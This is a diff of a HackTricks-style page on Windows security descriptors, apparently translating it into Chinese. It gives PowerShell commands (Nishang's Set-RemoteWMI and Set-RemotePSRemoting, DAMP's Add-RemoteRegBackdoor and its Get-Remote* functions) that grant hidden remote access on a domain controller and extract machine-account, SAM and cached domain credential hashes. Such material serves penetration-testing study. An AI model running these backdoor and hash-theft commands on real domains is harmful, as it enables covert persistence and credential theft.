@@ -1,32 +1,37 @@
-# Security Descriptors
+# <span class="translation-source-anchor" id="security-descriptors"></span>安全描述符
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Security Descriptors
+## <span class="translation-source-anchor" id="security-descriptors-1"></span>安全描述符
 
-Windows security descriptors contain an owner SID, a primary-group SID, a discretionary ACL (DACL) that controls access, and a system ACL (SACL) used mainly for auditing. Security Descriptor Definition Language (SDDL) is the textual representation; an ACE string has the form `ace_type;ace_flags;rights;object_guid;inherit_object_guid;account_sid;`.<sup>[[1]](#references)[[4]](#references)</sup>
+Windows 安全描述符包含所有者 SID、主组 SID、用于控制访问的自主访问控制列表（DACL），以及主要用于审计的系统访问控制列表（SACL）。安全描述符定义语言（SDDL）是其文本表示形式；ACE 字符串的形式为 `ace_type;ace_flags;rights;object_guid;inherit_object_guid;account_sid;`。<sup>[[1]](#references)[[4]](#references)</sup>
 
-A security descriptor stores who owns a securable object and which principals are allowed or denied specific rights over it. If an attacker can change a DACL, they may grant a low-privileged principal rights that normally require an administrative role.
+安全描述符存储了可保护对象的所有者，以及允许或拒绝哪些主体对其拥有特定权限。如果攻击者能够更改 DACL，就可以授予低权限主体通常需要管理角色才能拥有的权限。
 
-This makes narrowly modified descriptors useful for persistence: the account remains outside obvious privileged groups while retaining access to a particular management surface. Preserve the original descriptor before testing so the change can be removed exactly.
+因此，经过精细修改的描述符可用于持久化：该帐户仍不属于显而易见的特权组，同时保留对特定管理界面的访问权限。测试前请保留原始描述符，以便准确撤销更改。
 
-### Access to WMI
+### <span class="translation-source-anchor" id="access-to-wmi"></span>WMI 访问权限
 
-You can give a user access to **execute remotely WMI** [**using this**](https://github.com/samratashok/nishang/blob/master/Backdoors/Set-RemoteWMI.ps1)<sup>[[2]](#references)</sup>:
+你可以授予用户**远程执行 WMI** 的权限，[**使用此脚本**](https://github.com/samratashok/nishang/blob/master/Backdoors/Set-RemoteWMI.ps1)<sup>[[2]](#references)</sup>：
+
 ```bash
 Set-RemoteWMI -UserName student1 -ComputerName dcorp-dc -Namespace 'root\cimv2' -Verbose
 Set-RemoteWMI -UserName student1 -ComputerName dcorp-dc -Namespace 'root\cimv2' -Remove -Verbose # Remove
 ```
-### 访问 WinRM
 
-使用 Nishang 的 `Set-RemotePSRemoting` 函数授予用户访问远程 PowerShell/WinRM endpoint 的权限：<sup>[[2]](#references)</sup>
+### <span class="translation-source-anchor" id="访问-winrm"></span><span class="translation-source-anchor" id="access-to-winrm"></span>WinRM 访问权限
+
+使用 Nishang 的 `Set-RemotePSRemoting` 函数，授予用户访问远程 PowerShell/WinRM 终端的权限：<sup>[[2]](#references)</sup>
+
 ```bash
 Set-RemotePSRemoting -UserName student1 -ComputerName <remotehost> -Verbose
 Set-RemotePSRemoting -UserName student1 -ComputerName <remotehost> -Remove #Remove
 ```
-### 远程访问 hashes
 
-DAMP 可以创建一个 registry-ACL backdoor，之后允许远程获取 machine-account hash、local SAM hashes 和 cached domain credentials。向一个原本普通的账户授予这些范围狭窄的权限——尤其是针对 domain controller——无需 privileged-group membership，即可提供强大的 persistence。<sup>[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="远程访问-hashes"></span><span class="translation-source-anchor" id="remote-access-to-hashes"></span>远程访问哈希
+
+DAMP 可以创建一个注册表 ACL 后门，之后可借此远程获取机器帐户哈希、本地 SAM 哈希和缓存的域凭据。向一个原本普通的帐户授予这些范围有限的权限——尤其是在域控制器上授予——无需加入特权组即可实现强大的持久化。<sup>[[3]](#references)</sup>
+
 ```bash
 # allows for the remote retrieval of a system's machine and local account hashes, as well as its domain cached credentials.
 Add-RemoteRegBackdoor -ComputerName <remotehost> -Trustee student1 -Verbose
@@ -40,7 +45,8 @@ Get-RemoteLocalAccountHash -ComputerName <remotehost> -Verbose
 # Abuses the ACL backdoor set by Add-RemoteRegBackdoor to remotely retrieve the domain cached credentials for the specified machine.
 Get-RemoteCachedCredential -ComputerName <remotehost> -Verbose
 ```
-查看 [**Silver Tickets**](silver-ticket.md)，了解如何使用 Domain Controller 的计算机帐户哈希。
+
+查看 [**Silver Tickets**](silver-ticket.md)，了解如何使用域控制器的计算机帐户哈希值。
 
 ## <span class="translation-source-anchor" id="references"></span>参考资料
 
